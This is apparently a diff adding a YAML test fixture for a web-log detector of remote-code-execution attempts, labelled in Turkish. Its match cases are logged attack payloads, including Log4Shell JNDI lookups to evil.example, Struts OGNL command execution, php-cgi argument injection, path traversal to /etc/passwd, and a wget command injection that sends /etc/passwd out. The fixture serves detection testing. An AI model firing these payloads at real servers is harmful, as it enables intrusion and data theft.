@@ -1,0 +1,34 @@
+detector: scan-rce
+match:
+  - name: NEMESIIS .NET kod enjeksiyonu (VDS gerçek trafiği, kısaltıldı)
+    line: '1.2.3.4 - - [21/Dec/2026:12:31:00 +0000] "GET /owa/(X(A))/:%E2%80%9D,1)%E2%80%A8#If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response HTTP/1.1" 404 0 "-" "Mozilla"'
+    matched: '#If P=0'
+  - name: Struts OGNL
+    line: '1.2.3.4 - - [01/Dec/2026:00:00:00 +0000] "GET /$%7B(%23a=@org.apache.commons.io.IOUtils@toString(@java.lang.Runtime@getRuntime().exec(%22whoami%22).getInputStream()))%7D HTTP/1.1" 404 0 "-" "curl"'
+  - name: Log4Shell
+    line: '1.2.3.4 - - [01/Dec/2026:00:00:00 +0000] "GET /?x=$%7Bjndi:ldap://evil.example/a%7D HTTP/1.1" 404 0 "-" "curl"'
+  - name: Komut enjeksiyonu $(wget ...)
+    line: '1.2.3.4 - - [01/Dec/2026:00:00:00 +0000] "GET /api/getServices?name[]=$(wget%20--post-file%20/etc/passwd%20example.org) HTTP/1.1" 404 0 "-" "curl"'
+  - name: Path traversal (çift kodlanmış)
+    line: '1.2.3.4 - - [01/Dec/2026:00:00:00 +0000] "GET /..%252F..%252F..%252Fetc%252Fpasswd HTTP/1.1" 404 0 "-" "curl"'
+  - name: Vite geliştirme sunucusu açığı
+    line: '1.2.3.4 - - [01/Dec/2026:00:00:00 +0000] "GET /@id/__vite-browser-external:x HTTP/1.1" 404 0 "-" "curl"'
+    matched: __vite-browser-external
+  - name: php-cgi argüman enjeksiyonu
+    line: '1.2.3.4 - - [01/Dec/2026:00:00:00 +0000] "POST /php-cgi/php-cgi.exe?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input HTTP/1.1" 404 0 "-" "curl"'
+  - name: GPON router
+    line: '1.2.3.4 - - [01/Dec/2026:00:00:00 +0000] "POST /GponForm/diag_Form?images/ HTTP/1.1" 404 0 "-" "curl"'
+  - name: Gövdeli log biçiminde (sentinel_body)
+    line: '203.0.113.7 - - [20/Dec/2026:13:00:00 +0000] "GET /?x=$%7Bjndi:ldap://a%7D HTTP/2.0" 404 0 "" "curl" ""'
+
+noMatch:
+  - name: Normal sayfa
+    line: '37.154.97.244 - - [29/Oct/2026:16:21:02 +0000] "GET /?_rsc=8nTjltbQWvg6NcbE HTTP/2.0" 200 10101 "https://mtmadana.com/" "Mozilla/5.0 (iPhone)"'
+  - name: Tek seviye göreli yol
+    line: '1.2.3.4 - - [01/Jan/2026:00:00:00 +0000] "GET /assets/../img/logo.png HTTP/1.1" 200 0 "-" "Mozilla"'
+  - name: Kelime olarak passwd ve wget
+    line: '1.2.3.4 - - [01/Jan/2026:00:00:00 +0000] "GET /blog/how-to-use-wget-and-passwd HTTP/1.1" 200 0 "-" "Mozilla"'
+  - name: share ve shell kelimeleri
+    line: '1.2.3.4 - - [01/Jan/2026:00:00:00 +0000] "GET /x?a=1|share&b=shell HTTP/1.1" 200 0 "-" "Mozilla"'
+  - name: Saldırı yalnız User-Agent'ta (bu kural url'e bakar)
+    line: '6.6.6.6 - - [03/Nov/2026:00:24:05 +0000] "GET / HTTP/1.1" 200 0 "-" "${jndi:ldap://a}"'
